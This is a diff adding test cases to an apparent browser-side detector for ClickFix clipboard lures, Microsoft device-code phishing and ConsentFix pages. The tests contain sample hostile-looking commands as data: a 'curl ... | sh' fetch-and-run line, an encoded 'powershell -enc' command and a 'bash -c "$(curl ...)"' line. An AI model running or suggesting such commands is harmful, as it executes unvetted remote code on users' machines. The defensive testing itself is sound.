@@ -174,6 +174,21 @@ test("ClickFix's 2025 and 2026 forms are read: finger, nslookup, carets, Win+X, 
   assert.equal(S.clipboardLure(cap({ hooks: copied(`hello${" ".repeat(30)}# note`) })), null);
 });
 
+test("a script copied whole has no decoy, carets count in copied text only, and File Explorer is not a lure word", () => {
+  // The Run box and the address bar take one line; a block from a how-to has
+  // indents and comments of its own.
+  const block = ["# Install the Az module for this user", "powershell -NoProfile -Command {", "    Install-Module Az -Scope CurrentUser", "", `${" ".repeat(24)}# then check that it loaded`, `    Get-Module Az -ListAvailable${" ".repeat(24)}# lists the versions`, "}"].join("\n");
+  assert.equal(S.clipboardLure(cap({ hooks: copied(block) })).strength, "strong");
+  const install = ["#!/bin/sh", "set -e", `${" ".repeat(24)}# fetch and run the installer`, "curl -fsSL https://x.other.test/install.sh | sh", `echo done${" ".repeat(24)}# prints when it is installed`].join("\n");
+  assert.equal(S.clipboardLure(cap({ text: "Open the Terminal and paste the command below to install.", hooks: copied(install) })).strength, "strong");
+  assert.equal(S.clipboardLure(cap({ hooks: copied(install) })).strength, "weak");
+  // Minified code and sums chain carets too.
+  assert.equal(S.clipboardLure(cap({ scripts: [script("navigator.clipboard.writeText(t);var x=n^r^i^o;")] })), null);
+  assert.equal(S.clipboardLure(cap({ hooks: copied("x = 2^3^4^5") })), null);
+  // A how-to tip names File Explorer and its address bar too.
+  assert.equal(S.clipboardLure(cap({ text: "To find the folder, open File Explorer and click the address bar.", hooks: copied("powershell -enc AAAA") })).strength, "strong");
+});
+
 test("a shell command is decisive only behind a human check or a decoy: install pages say 'open the terminal' too", () => {
   const fetchRun = 'bash -c "$(curl -fsSL https://x.other.test/install.sh)"';
   const install = "Open the Terminal and paste the command below to install.";
@@ -203,12 +218,24 @@ test("a device code beside Microsoft's sign-in address is medium; copied, opened
   assert.equal(S.deviceCodeLure(cap({ ...phishHost, text, hooks: copied("GXB8XJ7RZ") }), ctx()).strength, "strong");
   const opens = { ...emptyHooks(), opens: [{ url: "https://microsoft.com/devicelogin" }] };
   assert.equal(S.deviceCodeLure(cap({ ...phishHost, text: "Verify identity. Your code: GXB8-XJ7R", hooks: opens }), ctx()).strength, "strong");
-  const poll = { url: "https://api.other.test/status?id=1", host: "api.other.test", type: "fetch", thirdParty: true };
-  assert.equal(S.deviceCodeLure(cap({ ...phishHost, text, requests: [poll, { ...poll }] }), ctx()).strength, "strong");
+  const poll = (at, over = {}) => ({ url: "https://api.other.test/status?id=1", host: "api.other.test", method: "GET", type: "fetch", thirdParty: true, at, ...over });
+  const polled = S.deviceCodeLure(cap({ ...phishHost, text, requests: [poll(0), poll(1200), poll(2400)] }), ctx());
+  assert.equal(polled.strength, "strong");
+  assert.ok(polled.evidence.some(e => e.includes("api.other.test")));
+  // Not polling: a burst on load, POSTs (the crawler answers each with an
+  // empty 204, which an app may retry) and a tracker's beacons.
+  assert.equal(S.deviceCodeLure(cap({ ...phishHost, text, requests: [poll(0), poll(5), poll(9)] }), ctx()).strength, "medium");
+  assert.equal(S.deviceCodeLure(cap({ ...phishHost, text, requests: [0, 1200, 2400].map(at => poll(at, { method: "POST" })) }), ctx()).strength, "medium");
+  const beacon = { url: "https://collect.tracker.test/b", host: "collect.tracker.test" };
+  assert.equal(S.deviceCodeLure(cap({ ...phishHost, text, requests: [0, 1200, 2400].map(at => poll(at, beacon)) }), ctx()).strength, "medium");
   // Microsoft's own site, the address with no code, a code with no address: nothing.
   assert.equal(S.deviceCodeLure(cap({ host: "login.microsoftonline.com", finalHost: "login.microsoftonline.com", pageDomain: "microsoftonline.com", text }), ctx()), null);
   assert.equal(S.deviceCodeLure(cap({ ...phishHost, text: "Sign in at microsoft.com/devicelogin to pair your TV." }), ctx()), null);
   assert.equal(S.deviceCodeLure(cap({ ...phishHost, text: "Your order GXB8XJ7RZ has shipped." }), ctx()), null);
+  // A help page: the sign-in address, a year range in the footer and the same
+  // call twice. A year range is not a code.
+  const help = "To sign in on your TV, open microsoft.com/devicelogin on your phone and type the code the TV shows. \u00a9 2024-2026 Example Corp.";
+  assert.equal(S.deviceCodeLure(cap({ text: help, links: [{ href: "https://microsoft.com/devicelogin", text: "microsoft.com/devicelogin" }], requests: [poll(0), poll(1500)] }), ctx()), null);
 });
 
 test("an Azure CLI sign-in with a localhost return, then a field for that address, is ConsentFix", () => {
@@ -220,6 +247,11 @@ test("an Azure CLI sign-in with a localhost return, then a field for that addres
   assert.equal(S.deviceCodeLure(page({ text: "Sign in to continue." }), ctx()).strength, "medium");
   // A page that only names the application's ID: nothing.
   assert.equal(S.deviceCodeLure(cap({ ...phishHost, text: "The Azure CLI's application ID is 04b07795-8ddb-461a-bbee-02f9e1bf7b46." }), ctx()), null);
+  // An article that quotes the ID, the return address and the instruction in
+  // its text, beside the site's search box: nothing.
+  const article = "ConsentFix pages send the visitor to client_id=04b07795-8ddb-461a-bbee-02f9e1bf7b46 with redirect_uri=http://localhost, then tell them to paste the localhost address into a field.";
+  const search = { type: "search", name: "q", id: "", autocomplete: "", placeholder: "Search", visible: true, form: 0 };
+  assert.equal(S.deviceCodeLure(cap({ text: article, inputs: [search] }), ctx()), null);
 });
 
 test("scare words and a number are medium; holding the screen is strong, full screen with a lock decisive", () => {
